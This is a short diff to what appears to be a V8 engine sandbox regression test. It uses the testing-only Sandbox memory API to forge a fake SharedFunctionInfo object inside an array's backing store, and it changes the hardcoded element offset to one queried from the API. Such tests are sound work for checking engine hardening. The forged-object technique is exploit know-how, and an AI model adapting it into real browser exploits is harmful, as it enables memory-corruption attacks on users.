@@ -12,6 +12,8 @@ const kSharedFunctionInfoType =
 const kJSFunctionSFIOffset =
     Sandbox.getFieldOffset(kJSFunctionType, 'shared_function_info');
 const kJSArrayElementsOffset = Sandbox.getFieldOffset(kJSArrayType, 'elements');
+const kFixedDoubleArrayValuesOffset = Sandbox.getFieldOffset(
+    Sandbox.getInstanceTypeIdFor('FIXED_DOUBLE_ARRAY_TYPE'), 'values');
 const kSharedFunctionInfoTrustedFunctionDataOffset =
     Sandbox.getFieldOffset(kSharedFunctionInfoType, 'trusted_function_data');
 
@@ -38,7 +40,7 @@ let sfi_map = memory.getUint32(real_sfi_ptr, true);
 // Find the elements backing store of the fake array
 let elements_ptr =
     memory.getUint32(fake_sfi_addr + kJSArrayElementsOffset, true) & ~3;
-let fake_obj_addr = elements_ptr + 8;  // Skip fixed array header
+let fake_obj_addr = elements_ptr + kFixedDoubleArrayValuesOffset;
 
 // Write the valid SFI Map to offset 0 of our fake object
 memory.setUint32(fake_obj_addr, sfi_map, true);
